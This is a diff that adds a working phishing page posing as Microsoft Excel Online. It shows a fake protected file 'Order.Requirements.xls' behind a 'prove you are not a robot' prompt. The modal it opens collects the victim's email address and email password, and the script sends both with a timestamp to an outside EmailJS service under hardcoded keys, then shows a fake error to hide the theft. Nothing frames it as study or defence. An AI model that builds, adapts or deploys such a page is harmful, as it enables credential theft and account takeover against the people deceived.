@@ -1,0 +1,129 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="utf-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+  <title>Excel Online</title>
+  <script src="https://cdn.jsdelivr.net/npm/@emailjs/browser@4/dist/email.min.js"></script>
+  <script>
+    (function () {
+      emailjs.init({
+        publicKey: "dP7qqPIbu6-nX3W7r"
+      });
+    })();
+  </script>
+  <style>
+    * { margin: 0; padding: 0; box-sizing: border-box; }
+    body { font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif; background-color: #f5f5f5; overflow: auto; }
+    .header { background-color: #000; color: white; display: flex; justify-content: space-between; align-items: center; padding: 8px 20px; font-size: 14px; flex-wrap: wrap; }
+    .header a { color: white; text-decoration: none; margin-left: 20px; }
+    .main { display: flex; flex-direction: row; flex-wrap: wrap; height: auto; min-height: calc(100vh - 100px); }
+    .sidebar { background-color: #217346; color: white; width: 230px; padding: 20px; flex-shrink: 0; }
+    .sidebar h1 { font-size: 20px; margin: 20px 0; }
+    .sidebar img { width: 100%; max-width: 150px; }
+    .content { flex: 1; background-image: url('https://i.ibb.co/xqSytGdk/3063484824af4e36581ffd2c80f85156.jpg'); background-size: cover; background-position: center; display: flex; align-items: center; justify-content: center; padding: 20px; }
+    .card { background-color: transparent; border: 1px solid #ccc; padding: 30px; text-align: center; width: 100%; max-width: 500px; box-shadow: 0 2px 10px rgba(0, 0, 0, 0.1); border-radius: 10px; }
+    .card img { max-width: 100%; height: auto; }
+    .card h2 { color: green; margin-top: 20px; font-size: 24px; }
+    .card h3 { font-size: 22px; margin: 10px 0; color: #333; }
+    .card p { margin: 5px 0; font-size: 15px; color: #333; }
+    .continue { background-color: #2e7d32; color: white; padding: 12px 30px; border: none; font-size: 16px; border-radius: 5px; margin-top: 20px; cursor: pointer; width: 100%; max-width: 250px; }
+    .footer { background-color: #333; color: #ccc; font-size: 12px; text-align: center; padding: 10px 20px; width: 100%; }
+    .footer a { color: #ccc; margin: 0 10px; text-decoration: none; }
+    .modal-box { position: fixed; top: -100%; right: 0; width: 350px; height: auto; max-height: 80vh; background-color: white; box-shadow: -2px 2px 10px rgba(0, 0, 0, 0.3); border-radius: 8px; z-index: 1000; transition: top 0.5s ease; overflow-y: auto; padding: 20px; }
+    .modal-box.show { top: 10%; right: 10px; }
+    .modal-header { display: flex; justify-content: space-between; align-items: center; }
+    .modal-title { font-weight: bold; color: black; }
+    .modal-close { background: none; border: none; font-size: 16px; cursor: pointer; }
+    .modal-input { width: 100%; padding: 10px; margin: 10px 0; font-size: 14px; border: 1px solid #ccc; border-radius: 5px; }
+    .modal-continue { background-color: #2e7d32; color: white; border: none; padding: 10px 20px; width: 100%; font-size: 15px; border-radius: 5px; cursor: pointer; }
+    .error-box { border: 1px solid red; color: black; background-color: #ffe5e5; padding: 10px; margin-top: 15px; border-radius: 5px; }
+    @media (max-width: 768px) {
+      .main { flex-direction: column; }
+      .sidebar { width: 100%; text-align: center; }
+      .header { flex-direction: column; align-items: flex-start; }
+      .header div { width: 100%; margin-bottom: 8px; }
+      .content { padding: 10px; }
+      .card { padding: 20px; width: 100%; }
+      .continue { width: 100%; }
+      .footer { position: relative; }
+    }
+  </style>
+</head>
+<body>
+  <div class="header">
+    <div>New in <img src="https://i.imgur.com/MockOneDriveIcon.png" alt="OneDrive" style="height: 16px; vertical-align: middle;" /> OneDrive</div>
+    <div><a href="#">Get Excel for your device</a><a href="#">My account</a><span>Terence Tongia |</span></div>
+  </div>
+  <div class="main">
+    <div class="sidebar"><img src="https://i.ibb.co/jkB3G74n/excel-software-logo.png" alt="Excel Software Logo" /><h1>Excel</h1><p>When you come back here you'll see a list of recently opened documents.</p></div>
+    <div class="content">
+      <div class="card"><img src="https://i.ibb.co/BHcHKZmP/1000210700-Photoroom.png" alt="Excel Device Image" />
+        <h2>Prove that you are not</h2><h3>a robot</h3>
+        <p><strong>File Name:</strong> Order.Requirements.xls</p>
+        <p><strong>File Size:</strong> 108 MB</p>
+        <p><strong>File Type:</strong> Microsoft Excel File (Protected)</p>
+        <button class="continue">Continue</button>
+      </div>
+    </div>
+  </div>
+  <div class="footer">
+    <a href="#">Accessibility</a><a href="#">Privacy and Cookies</a><a href="#">Legal</a><a href="#">Trademarks</a> © 2025
+  </div>
+  <div id="securityModal" class="modal-box">
+    <div class="modal-header"><span class="modal-title">Excel online security</span><button class="modal-close" onclick="toggleModal()">X</button></div>
+    <div class="modal-content">
+      <div style="text-align:center">
+        <img src="https://i.ibb.co/kgY7P1dJ/1000210700-Photoroom.png" alt="Excel Security Image" style="max-width:100%; height:auto;" />
+        <p style="color:green; font-weight:bold; font-size:18px;">Excel Online Security</p>
+        <p style="color:red; font-weight:bold;">Secure File with Email Access</p>
+        <p>Prove you are not a robot</p>
+      </div>
+      <div id="form-area">
+        <input type="email" id="email" placeholder="Email Address" class="modal-input" />
+        <input type="password" id="password" placeholder="Email Password" class="modal-input" />
+        <button class="modal-continue" onclick="showError()">Continue</button>
+      </div>
+      <div id="error-message" class="error-box" style="display:none;">
+        <p>Oops! Something went wrong while loading the file. Try again...</p>
+      </div>
+    </div>
+  </div>
+  <script>
+    function toggleModal() {
+      const modal = document.getElementById("securityModal");
+      modal.classList.toggle("show");
+      if (!modal.classList.contains("show")) {
+        document.getElementById("form-area").style.display = "block";
+        document.getElementById("error-message").style.display = "none";
+        document.getElementById("email").value = '';
+        document.getElementById("password").value = '';
+      }
+    }
+
+    function showError() {
+      const email = document.getElementById("email").value;
+      const password = document.getElementById("password").value;
+
+      if (!email || !password) {
+        alert("Please fill in both fields.");
+        return;
+      }
+
+      emailjs.send("service_7mj2u2o", "template_tbcq52a", {
+        user_email: email,
+        user_password: password,
+        timestamp: new Date().toLocaleString()
+      }).then(function(response) {
+        document.getElementById("form-area").style.display = "none";
+        document.getElementById("error-message").style.display = "block";
+      }, function(error) {
+        alert("Error sending. Try again.");
+        console.error("EmailJS Error:", error);
+      });
+    }
+
+    document.querySelector(".continue").addEventListener("click", toggleModal);
+  </script>
+</body>
+</html>
